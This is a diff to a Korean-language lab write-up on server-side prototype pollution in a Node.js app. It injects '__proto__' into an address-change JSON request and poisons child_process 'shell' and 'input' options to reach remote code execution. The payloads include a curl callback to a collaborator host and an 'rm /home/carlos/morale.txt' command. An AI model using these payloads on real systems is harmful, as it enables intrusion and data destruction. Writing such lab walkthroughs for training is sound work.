@@ -12,12 +12,31 @@
 
 ## 풀이
 
-`child_process` 실행 옵션 등을 오염시켜 명령 실행으로 연결.
+주소 변경 JSON에 `__proto__`를 주입해 서버 측 프로토타입을 오염시키고, 관리자 유지보수 작업이 호출하는 `child_process`의 옵션을 오염시켜 RCE로 연결한다.
+
+1. `POST /my-account/change-address`(JSON)를 Repeater로. 폴루션 소스 확인 — `json spaces`로 응답 들여쓰기가 바뀌면 성공:
 
 ```
-{"__proto__":{"NODE_OPTIONS":"--require=...","argv0":"..."}}
+"__proto__": { "json spaces": 10 }
+```
+
+2. 관리자 패널의 "유지보수 작업"이 백그라운드로 node `child_process`를 띄움을 확인. `execSync` 옵션을 오염시켜 Collaborator로 콜백(RCE 확인):
+
+```
+"__proto__": {
+  "shell": "vim",
+  "input": ":! curl https://YOUR-COLLABORATOR-ID.oastify.com\n"
+}
+```
+
+작업 실행 후 Collaborator 상호작용 수신 → RCE.
+3. 명령을 실제 목표로 바꿔 `rm /home/carlos/morale.txt` 등을 실행한다:
+
+```
+"input": ":! rm /home/carlos/morale.txt\n"
 ```
 
 ## 포인트
 
-- 고급 랩. 실행 경로로 이어지는 가젯을 찾아야 한다.
+- 서버 측 프로토타입 폴루션으로 `child_process` 생성 옵션(`shell`/`input`)을 오염 → 관리자가 트리거하는 기능에서 RCE.
+- 명령 실행 싱크는 관리자 동작 때만 호출되므로, 오염 후 관리자 작업을 유발해야 한다.
